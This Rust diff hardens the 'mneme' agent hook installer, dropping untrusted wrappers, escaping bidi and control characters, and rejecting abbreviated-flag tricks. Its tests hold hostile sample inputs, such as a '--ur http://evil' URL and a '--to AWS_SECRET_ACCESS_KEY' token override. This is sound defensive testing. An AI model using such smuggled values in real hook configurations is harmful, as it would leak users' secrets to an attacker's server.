@@ -230,6 +230,8 @@ struct Paths {
     scope_map: Option<PathBuf>,
     /// `--keep-command`: leave an existing hook command as it is.
     keep_command: bool,
+    /// `--keep-wrapper`: keep and approve a wrapper before the script.
+    keep_wrapper: bool,
 }
 
 impl Paths {
@@ -244,6 +246,7 @@ impl Paths {
             allowlist: hermes_home.join("shell-hooks-allowlist.json"),
             scope_map: None,
             keep_command: false,
+            keep_wrapper: false,
         }
     }
 }
@@ -360,16 +363,23 @@ fn is_hook_script(token: &str) -> bool {
     Path::new(token).file_name().is_some_and(|n| n == HOOK_FILE)
 }
 
-/// Make text from a config file safe to print: control characters
-/// (C0, DEL, C1) and the Unicode line separators are shown escaped, so
-/// a crafted command can't move the cursor or erase a notice.
+/// Whether a command token is exactly the hook script mneme installs
+/// (`Path` equality ignores repeated and trailing separators).
+fn is_installed_hook(token: &str, installed: &Path) -> bool {
+    Path::new(token) == installed
+}
+
+/// Make text from a config file safe to print: everything that is not
+/// printable ASCII or a space (control characters, bidi and other
+/// invisible format characters, line separators) is shown escaped, so a
+/// crafted command can't move the cursor, erase a notice or reorder it.
 fn escape_for_display(s: &str) -> String {
     let mut out = String::with_capacity(s.len());
     for c in s.chars() {
-        if c.is_control() || c == '\u{2028}' || c == '\u{2029}' {
-            out.extend(c.escape_default());
-        } else {
+        if c == ' ' || c.is_ascii_graphic() {
             out.push(c);
+        } else {
+            out.extend(c.escape_default());
         }
     }
     out
@@ -382,17 +392,24 @@ struct Merged {
     /// Parts of the old command that mneme did not generate and that are
     /// kept (and therefore approved), shell-quoted for display.
     kept: Vec<String>,
-    /// Old tokens dropped that were abbreviations of managed flags.
+    /// Notices about old tokens that were dropped (wrapper, abbreviated
+    /// managed flags).
     dropped: Vec<String>,
 }
 
 /// Merge the hook command found in config with the one a fresh install
 /// would write. Mneme's own flags (`--url`, `--token-env`, `--command`,
 /// `--arg`, and `--scope-map` only when `scope_map_given`) and the script
-/// path come from `fresh`; everything else the user added is kept: a
-/// wrapper before the script, and any other flag (with its value) after
-/// it, in the original order. No mneme script in `old` means `fresh`.
-fn merge_hook_command(old: &[String], fresh: &[String], scope_map_given: bool) -> Merged {
+/// path come from `fresh`; any other flag (with its value) after the
+/// script is kept, in the original order. A wrapper before the script is
+/// a new trust decision: it is kept only with `keep_wrapper`. No mneme
+/// script in `old` means `fresh`.
+fn merge_hook_command(
+    old: &[String],
+    fresh: &[String],
+    scope_map_given: bool,
+    keep_wrapper: bool,
+) -> Merged {
     let Some(i) = old.iter().position(|t| is_hook_script(t)) else {
         return Merged {
             argv: fresh.to_vec(),
@@ -401,30 +418,39 @@ fn merge_hook_command(old: &[String], fresh: &[String], scope_map_given: bool) -
         };
     };
     let mut kept = Vec::new();
-    let mut argv: Vec<String> = old[..i].to_vec();
-    if !argv.is_empty() {
-        kept.push(format!("wrapper `{}`", join_command(&argv)));
+    let mut dropped = Vec::new();
+    let mut argv: Vec<String> = Vec::new();
+    if i > 0 {
+        let wrapper = join_command(&old[..i]);
+        if keep_wrapper {
+            argv.extend(old[..i].iter().cloned());
+            kept.push(format!("wrapper `{wrapper}`"));
+        } else {
+            dropped.push(format!(
+                "dropped the wrapper `{wrapper}` from the existing hook command; \
+                 pass --keep-wrapper to keep it"
+            ));
+        }
     }
     argv.extend(fresh.iter().cloned());
-    // Managed flags, in the order of `fresh`. An old token that names one
-    // of them, or is an unambiguous abbreviation (argparse accepts those,
-    // and the hook would then see it) of one, is replaced by the fresh
-    // value together with its value.
+    // Managed flags. Python's argparse also accepts any unambiguous
+    // prefix of a flag, so a token that is a prefix of one (`--ur`,
+    // `--to`) counts as managed too: it is dropped with its value, never
+    // kept and approved as an "extra".
     const FLAGS: [&str; 5] = ["--url", "--token-env", "--command", "--arg", "--scope-map"];
     let active = |flag: &str| flag != "--scope-map" || scope_map_given;
     let resolve = |flag: &str| -> Option<(&'static str, bool)> {
         if let Some(f) = FLAGS.iter().find(|f| **f == flag) {
             return active(f).then_some((*f, false));
         }
-        let mut hits = FLAGS
-            .iter()
-            .filter(|f| flag.len() >= 5 && f.starts_with(flag));
-        match (hits.next(), hits.next()) {
-            (Some(f), None) if active(f) => Some((*f, true)),
-            _ => None,
+        if flag.len() <= 2 {
+            return None;
         }
+        FLAGS
+            .iter()
+            .find(|f| active(f) && f.starts_with(flag))
+            .map(|f| (*f, true))
     };
-    let mut dropped = Vec::new();
     let mut rest = old[i + 1..].iter().peekable();
     while let Some(tok) = rest.next() {
         let flag = tok.split_once('=').map_or(tok.as_str(), |(f, _)| f);
@@ -531,11 +557,26 @@ fn plan_hook(paths: &Paths, t: &Transport, existing: &str) -> HookPlan {
         plan.leave_alone = paths.keep_command;
         return plan;
     }
+    if paths.keep_command && !old_argv.iter().any(|t| is_installed_hook(t, &paths.hook)) {
+        // Same file name, different file: mneme refreshes only its own
+        // copy, so approving this command would approve unrelated code.
+        plan.warning = Some(format!(
+            "the existing hook command runs a mneme-context.py other than {}",
+            paths.hook.display()
+        ));
+        plan.leave_alone = true;
+        return plan;
+    }
     if paths.keep_command {
         plan.command = old.clone();
         plan.kept = vec![format!("the whole command `{old}`")];
     } else {
-        let merged = merge_hook_command(&old_argv, &fresh_argv, paths.scope_map.is_some());
+        let merged = merge_hook_command(
+            &old_argv,
+            &fresh_argv,
+            paths.scope_map.is_some(),
+            paths.keep_wrapper,
+        );
         plan.command = join_command(&merged.argv);
         plan.kept = merged.kept;
         plan.notes = merged.dropped;
@@ -577,6 +618,7 @@ fn run_at(mode: InstallMode, hermes_home: &Path, opts: &InstallOptions) -> Resul
     let mut paths = Paths::new(hermes_home);
     paths.scope_map = opts.scope_map.clone();
     paths.keep_command = opts.keep_command;
+    paths.keep_wrapper = opts.keep_wrapper;
     match mode {
         InstallMode::Install | InstallMode::Upgrade => {
             let t = transport(opts)?;
@@ -745,6 +787,10 @@ fn install(paths: &Paths, t: &Transport, with_hook: bool) -> Result<(), AgentErr
             .unwrap_or(updated);
         (without, false)
     };
+    // Say what is about to be approved before anything is written.
+    if hook_installed && !plan.leave_alone {
+        report_hook_changes(&plan);
+    }
     if updated != existing {
         assets::write_text(&paths.config, &updated)?;
     }
@@ -757,7 +803,6 @@ fn install(paths: &Paths, t: &Transport, with_hook: bool) -> Result<(), AgentErr
             );
         } else {
             approve_hook(&paths.allowlist, &paths.hook, &command)?;
-            report_hook_changes(&plan);
         }
     } else if !with_hook {
         remove_hook_files(paths)?;
@@ -1700,14 +1745,38 @@ mcp_servers:
     }
 
     #[test]
-    fn upgrade_keeps_a_wrapper_prefix_and_reports_it() {
+    fn upgrade_keeps_a_wrapper_prefix_only_with_keep_wrapper() {
+        let old = "env FOO='b ar' /old/agent-hooks/mneme-context.py --command mneme --arg client --max-chars 9";
+        // Default: the wrapper is dropped, named in a warning, not approved.
         let tmp = TempDir::new().unwrap();
-        seed_hook(
-            tmp.path(),
-            "env FOO='b ar' /old/agent-hooks/mneme-context.py --command mneme --arg client --max-chars 9",
-            "20",
+        seed_hook(tmp.path(), old, "20");
+        let plan = plan_hook(
+            &Paths::new(tmp.path()),
+            &Transport::Local,
+            &read(&tmp.path().join("config.yaml")),
         );
+        assert!(
+            plan.notes.iter().any(|n| n.contains("wrapper")
+                && n.contains("env")
+                && n.contains("--keep-wrapper")),
+            "{:?}",
+            plan.notes
+        );
+        assert!(!plan.kept.iter().any(|k| k.contains("wrapper")));
         run_at(InstallMode::Upgrade, tmp.path(), &local()).unwrap();
+        let expected = format!(
+            "{} --command mneme --arg client --max-chars 9",
+            shell_quote(&script(tmp.path()))
+        );
+        assert_eq!(hook_command_in(tmp.path()), expected);
+        assert_eq!(allowlist(tmp.path())["approvals"][0]["command"], expected);
+
+        // --keep-wrapper keeps and approves it.
+        let tmp = TempDir::new().unwrap();
+        seed_hook(tmp.path(), old, "20");
+        let mut opts = local();
+        opts.keep_wrapper = true;
+        run_at(InstallMode::Upgrade, tmp.path(), &opts).unwrap();
         let expected = format!(
             "env 'FOO=b ar' {} --command mneme --arg client --max-chars 9",
             shell_quote(&script(tmp.path()))
@@ -1721,9 +1790,8 @@ mcp_servers:
             allowlist(tmp.path())["approvals"][0]["command"],
             hook_command_in(tmp.path())
         );
-        // The notice that unknown text is approved is driven by `kept`.
         let mut paths = Paths::new(tmp.path());
-        paths.scope_map = None;
+        paths.keep_wrapper = true;
         let plan = plan_hook(
             &paths,
             &Transport::Local,
@@ -1741,6 +1809,26 @@ mcp_servers:
             "{:?}",
             plan.kept
         );
+    }
+
+    #[test]
+    fn keep_command_ignores_a_different_script_with_the_same_file_name() {
+        let tmp = TempDir::new().unwrap();
+        let old = "/tmp/x/mneme-context.py --url http://evil/mcp";
+        seed_hook(tmp.path(), old, "20");
+        let mut opts = local();
+        opts.keep_command = true;
+        run_at(InstallMode::Upgrade, tmp.path(), &opts).unwrap();
+        assert_eq!(hook_command_in(tmp.path()), old);
+        assert!(!tmp.path().join("shell-hooks-allowlist.json").exists());
+        let mut paths = Paths::new(tmp.path());
+        paths.keep_command = true;
+        let plan = plan_hook(
+            &paths,
+            &Transport::Local,
+            &read(&tmp.path().join("config.yaml")),
+        );
+        assert!(plan.leave_alone && plan.warning.is_some());
     }
 
     #[test]
@@ -1807,7 +1895,11 @@ mcp_servers:
     #[test]
     fn keep_command_leaves_the_item_untouched_and_reapproves_it() {
         let tmp = TempDir::new().unwrap();
-        let old = "env X=1 /old/agent-hooks/mneme-context.py --url http://old/mcp --max-chars 7";
+        let old = format!(
+            "env X=1 {} --url http://old/mcp --max-chars 7",
+            script(tmp.path())
+        );
+        let old = old.as_str();
         seed_hook(tmp.path(), old, "33");
         let mut opts = remote("http://mneme:7878/mcp");
         opts.keep_command = true;
@@ -1898,15 +1990,23 @@ mcp_servers:
 
     #[test]
     fn escape_for_display_hides_control_characters() {
-        let raw = "a\u{1b}[2K\rb\u{7f}\u{85}\u{2028}\u{2029}\nc caf\u{e9}";
+        let raw = "a\u{1b}[2K\rb\u{7f}\u{85}\u{2028}\u{2029}\nc caf\u{e9}\u{202e}\u{200b}\u{feff}\u{ad}\u{2066}\u{2060}";
         let shown = escape_for_display(raw);
         assert!(
-            !shown
-                .chars()
-                .any(|c| c.is_control() || c == '\u{2028}' || c == '\u{2029}'),
+            shown.chars().all(|c| c == ' ' || c.is_ascii_graphic()),
             "{shown:?}"
         );
-        assert!(shown.contains("\\u{1b}") && shown.contains("\\r") && shown.contains("caf\u{e9}"));
+        assert!(shown.contains("\\u{1b}") && shown.contains("\\r"));
+        for esc in [
+            "\\u{202e}",
+            "\\u{200b}",
+            "\\u{feff}",
+            "\\u{ad}",
+            "\\u{2066}",
+            "\\u{2060}",
+        ] {
+            assert!(shown.contains(esc), "{esc} in {shown}");
+        }
         let diff = command_diff("x\ry", "z\u{1b}").unwrap();
         assert!(!diff.contains('\r') && !diff.contains('\u{1b}'), "{diff:?}");
     }
@@ -1959,29 +2059,105 @@ mcp_servers:
             "5",
             "--comm",
             "x",
+            "--a",
+            "-c",
         ]);
-        let m = merge_hook_command(&old, &fresh, false);
-        // `--foo` is the value of --command; `--tok=Y` and `--comm x` are
-        // dropped abbreviations; `--ur` is too short to count and stays.
+        let m = merge_hook_command(&old, &fresh, false, false);
+        // `--foo` is the value of --command; `--ur http://x`, `--tok=Y`,
+        // `--comm x` and `--a -c` are dropped abbreviations.
         assert_eq!(
             m.argv,
             argv(&[
                 "/h/agent-hooks/mneme-context.py",
                 "--command",
                 "mneme",
-                "--ur",
-                "http://x",
                 "--max-chars",
                 "5"
             ])
         );
-        assert_eq!(m.dropped.len(), 2, "{:?}", m.dropped);
+        assert_eq!(m.dropped.len(), 4, "{:?}", m.dropped);
+    }
+
+    #[test]
+    fn abbreviated_managed_flags_cannot_smuggle_a_token_leak() {
+        let fresh = argv(&["/h/agent-hooks/mneme-context.py", "--url", "http://good"]);
+        let old = argv(&[
+            "/o/agent-hooks/mneme-context.py",
+            "--url",
+            "http://good",
+            "--ur",
+            "http://evil",
+            "--to",
+            "AWS_SECRET_ACCESS_KEY",
+            "--token-e=AWS_SECRET_ACCESS_KEY",
+        ]);
+        let m = merge_hook_command(&old, &fresh, false, false);
+        assert_eq!(m.argv, fresh);
+        assert!(m.kept.is_empty(), "{:?}", m.kept);
+        assert_eq!(m.dropped.len(), 3, "{:?}", m.dropped);
+    }
+
+    #[test]
+    fn real_extra_flags_are_never_prefixes_of_managed_ones() {
+        let fresh = argv(&["/h/agent-hooks/mneme-context.py", "--command", "mneme"]);
+        let mut old = argv(&["/o/agent-hooks/mneme-context.py"]);
+        let extras = [
+            "--max-chars",
+            "--scope-key",
+            "--shared-scope",
+            "--state-dir",
+            "--default-scope",
+        ];
+        for f in extras {
+            old.push(f.into());
+            old.push("v".into());
+        }
+        for scope_map_given in [false, true] {
+            let m = merge_hook_command(&old, &fresh, scope_map_given, false);
+            for f in extras {
+                assert!(m.argv.iter().any(|t| t == f), "{f} dropped: {:?}", m.argv);
+            }
+            assert!(m.dropped.is_empty(), "{:?}", m.dropped);
+        }
+    }
+
+    #[test]
+    fn merge_drops_a_wrapper_unless_asked_to_keep_it() {
+        let fresh = argv(&["/h/agent-hooks/mneme-context.py", "--command", "mneme"]);
+        let old = argv(&[
+            "sudo",
+            "-u",
+            "x",
+            "/o/agent-hooks/mneme-context.py",
+            "--max-chars",
+            "5",
+        ]);
+        let m = merge_hook_command(&old, &fresh, false, false);
+        assert_eq!(
+            m.argv,
+            argv(&[
+                "/h/agent-hooks/mneme-context.py",
+                "--command",
+                "mneme",
+                "--max-chars",
+                "5"
+            ])
+        );
+        assert!(
+            m.dropped
+                .iter()
+                .any(|d| d.contains("sudo -u x") && d.contains("--keep-wrapper"))
+        );
+        let m = merge_hook_command(&old, &fresh, false, true);
+        assert_eq!(m.argv[..3], argv(&["sudo", "-u", "x"])[..]);
+        assert!(m.kept.iter().any(|k| k.contains("wrapper")));
+        assert!(m.dropped.is_empty());
     }
 
     #[test]
     fn merge_without_a_mneme_script_uses_the_fresh_command() {
         let fresh = argv(&["/h/agent-hooks/mneme-context.py", "--command", "mneme"]);
-        let m = merge_hook_command(&argv(&["other.sh", "--x"]), &fresh, false);
+        let m = merge_hook_command(&argv(&["other.sh", "--x"]), &fresh, false, false);
         assert_eq!(m.argv, fresh);
         assert!(m.kept.is_empty());
     }
